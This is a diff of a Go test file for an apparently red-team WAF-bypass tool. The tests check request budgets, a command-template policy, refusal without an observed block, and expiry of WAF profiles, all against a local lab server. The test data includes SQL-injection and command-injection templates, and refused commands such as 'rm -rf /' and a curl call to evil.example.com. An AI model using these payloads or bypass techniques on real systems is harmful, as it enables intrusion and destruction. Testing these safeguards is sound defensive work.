@@ -11,7 +11,9 @@ import (
 	"strings"
 	"sync"
 	"testing"
+	"time"
 
+	"github.com/Autumn-27/artex/db"
 	"github.com/Autumn-27/artex/traffic"
 	actool "github.com/Autumn-27/norma/tool"
 )
@@ -376,5 +378,178 @@ func TestWAFBypassRefusesOutOfScopeTarget(t *testing.T) {
 	}
 	if rec.count() != 0 {
 		t.Fatalf("%d requests were sent out of scope", rec.count())
+	}
+}
+
+// B2: the request budget is enforced before every send, so no oracle can
+// overrun it. max_requests=1 leaves only the calibration; max_requests=2 lets the
+// oracle start and then cuts it off mid-way.
+func TestWAFBypassNeverExceedsTheRequestBudget(t *testing.T) {
+	for _, tc := range []struct {
+		name   string
+		verify map[string]any
+		tamper string
+	}{
+		{"sqli_boolean", map[string]any{"type": "sqli_boolean", "param": "q", "in": "query"}, "sqli_comment_split"},
+		{"sqli_timing", map[string]any{"type": "sqli_timing", "param": "q", "in": "query", "template": "1' AND SLEEP({delay})-- -"}, "sqli_comment_split"},
+		{"cmd_marker", map[string]any{"type": "cmd_marker", "param": "q", "in": "query", "template": "127.0.0.1; {{CMD}}"}, "cmd_ifs"},
+	} {
+		for _, budget := range []int{1, 2} {
+			srv := newWAFLabServer(t, "UNION SELECT")
+			store := guardTaskStore(t)
+			rec := newRedteamMemoryRecorder()
+			rec.seed("benign", "GET", srv.URL+"/search?q=hello", nil, nil, 200, nil, "ok")
+			rec.seed("blocked", "GET", srv.URL+"/search?q=1%20UNION%20SELECT", nil, nil, 403, nil,
+				"Request blocked by the web application firewall")
+
+			res := callTool(t, NewToolSet(store, "worker").wafBypassTool(), redteamCtx(rec, true), map[string]any{
+				"blocked_exchange_id": "blocked",
+				"benign_exchange_id":  "benign",
+				"mode":                "payload",
+				"tampers":             []string{tc.tamper},
+				"verify":              tc.verify,
+				"max_requests":        budget,
+			})
+			if res.IsError {
+				t.Fatalf("%s/%d: %s", tc.name, budget, res.Flatten())
+			}
+			var out struct {
+				RequestsSent     int    `json:"requests_sent"`
+				Stopped          string `json:"stopped"`
+				SemanticVerified bool   `json:"semantic_verified"`
+			}
+			if err := json.Unmarshal([]byte(res.Flatten()), &out); err != nil {
+				t.Fatalf("%s/%d output: %v %q", tc.name, budget, err, res.Flatten())
+			}
+			if out.RequestsSent > budget {
+				t.Fatalf("%s/%d: requests_sent = %d, budget %d", tc.name, budget, out.RequestsSent, budget)
+			}
+			if srv.count() > budget {
+				t.Fatalf("%s/%d: the target saw %d requests, budget %d", tc.name, budget, srv.count(), budget)
+			}
+			if out.Stopped != "budget" {
+				t.Fatalf("%s/%d: stopped = %q, want budget", tc.name, budget, out.Stopped)
+			}
+			if out.SemanticVerified {
+				t.Fatalf("%s/%d: a budget-cut run must not claim a verdict", tc.name, budget)
+			}
+		}
+	}
+}
+
+// B4: a cmd_marker template is a command, so its fixed part must pass the policy.
+func TestWAFBypassCmdMarkerTemplatePolicy(t *testing.T) {
+	srv := newWAFLabServer(t, "UNION SELECT")
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	rec.seed("blocked", "GET", srv.URL+"/search?q=1%20UNION%20SELECT", nil, nil, 403, nil, "Forbidden")
+
+	for _, template := range []string{
+		"id; rm -rf / # {{CMD}}",
+		"crontab -l; {{CMD}}",
+		"curl http://evil.example.com/x; {{CMD}}",
+		"{{CMD}} {{CMD}}",
+	} {
+		before := srv.count()
+		res := callTool(t, NewToolSet(store, "worker").wafBypassTool(), redteamCtx(rec, true), map[string]any{
+			"blocked_exchange_id": "blocked",
+			"mode":                "payload",
+			"tampers":             []string{"cmd_ifs"},
+			"verify": map[string]any{
+				"type": "cmd_marker", "param": "q", "in": "query", "template": template,
+			},
+		})
+		if !res.IsError || !strings.Contains(res.Flatten(), "refused by policy") {
+			t.Fatalf("%q: %v %q", template, res.IsError, res.Flatten())
+		}
+		if srv.count() != before {
+			t.Fatalf("%q: %d requests were sent", template, srv.count()-before)
+		}
+	}
+}
+
+// AC-WAF-05: a profile that shows no refusal is not a bypass target, and no
+// variant is sent.
+func TestWAFBypassSendsNothingWithoutARealBlock(t *testing.T) {
+	srv := newWAFLabServer(t, "")
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	rec.seed("benign", "GET", srv.URL+"/search?q=hello", nil, nil, 200, nil, "ok")
+	rec.seed("same", "GET", srv.URL+"/search?q=hi", nil, nil, 200, nil, "ok")
+
+	res := callTool(t, NewToolSet(store, "worker").wafBypassTool(), redteamCtx(rec, true), map[string]any{
+		"blocked_exchange_id": "same",
+		"benign_exchange_id":  "benign",
+		"mode":                "protocol",
+	})
+	if res.IsError {
+		t.Fatalf("waf_bypass failed: %s", res.Flatten())
+	}
+	var out struct {
+		Stopped      string           `json:"stopped"`
+		RequestsSent int              `json:"requests_sent"`
+		Candidates   []map[string]any `json:"candidates"`
+	}
+	if err := json.Unmarshal([]byte(res.Flatten()), &out); err != nil {
+		t.Fatalf("output: %v %q", err, res.Flatten())
+	}
+	if out.Stopped != "no_block_observed" || out.RequestsSent != 0 || len(out.Candidates) != 0 {
+		t.Fatalf("outcome = %+v (%s)", out, res.Flatten())
+	}
+	if srv.count() != 0 {
+		t.Fatalf("the target saw %d requests", srv.count())
+	}
+}
+
+// AC-WAF-12: a profile past its TTL is refused and marked expired by the list.
+func TestWAFProfileTTLIsEnforced(t *testing.T) {
+	srv := newWAFLabServer(t, "UNION SELECT")
+	store := guardTaskStore(t)
+	rec := newRedteamMemoryRecorder()
+	rec.seed("blocked", "GET", srv.URL+"/search?q=1%20UNION%20SELECT", nil, nil, 403, nil, "Forbidden")
+
+	past := time.Now().Add(-time.Hour).UTC().Format(time.RFC3339)
+	stale := addGuardNode(t, store, db.KindFact, map[string]any{
+		"subtype": "waf_profile", "host": "127.0.0.1", "route_key": "GET /search",
+		"block_kind": "status_403", "block_status": 403, "confidence": "observed",
+		"observed_at": past, "expires_at": past,
+		"seed_exchange_id": "blocked", "evidence_ids": []string{"blocked"},
+	}, "confirmed")
+
+	res := callTool(t, NewToolSet(store, "worker").wafBypassTool(), redteamCtx(rec, true), map[string]any{
+		"profile_id": stale,
+		"mode":       "protocol",
+	})
+	if !res.IsError || !strings.Contains(res.Flatten(), "expired") {
+		t.Fatalf("expired profile: %v %q", res.IsError, res.Flatten())
+	}
+	if srv.count() != 0 {
+		t.Fatalf("an expired profile sent %d requests", srv.count())
+	}
+
+	listed := callTool(t, NewToolSet(store, "worker").wafProfileListTool(), redteamCtx(rec, true), map[string]any{})
+	if listed.IsError {
+		t.Fatalf("waf_profile_list failed: %s", listed.Flatten())
+	}
+	var list struct {
+		Profiles []struct {
+			ID      int64 `json:"id"`
+			Expired bool  `json:"expired"`
+		} `json:"profiles"`
+	}
+	if err := json.Unmarshal([]byte(listed.Flatten()), &list); err != nil {
+		t.Fatalf("list output: %v %q", err, listed.Flatten())
+	}
+	found := false
+	for _, p := range list.Profiles {
+		if p.ID == stale {
+			found = true
+			if !p.Expired {
+				t.Fatal("an expired profile is not marked")
+			}
+		}
+	}
+	if !found {
+		t.Fatalf("the profile is not listed: %+v", list.Profiles)
 	}
 }
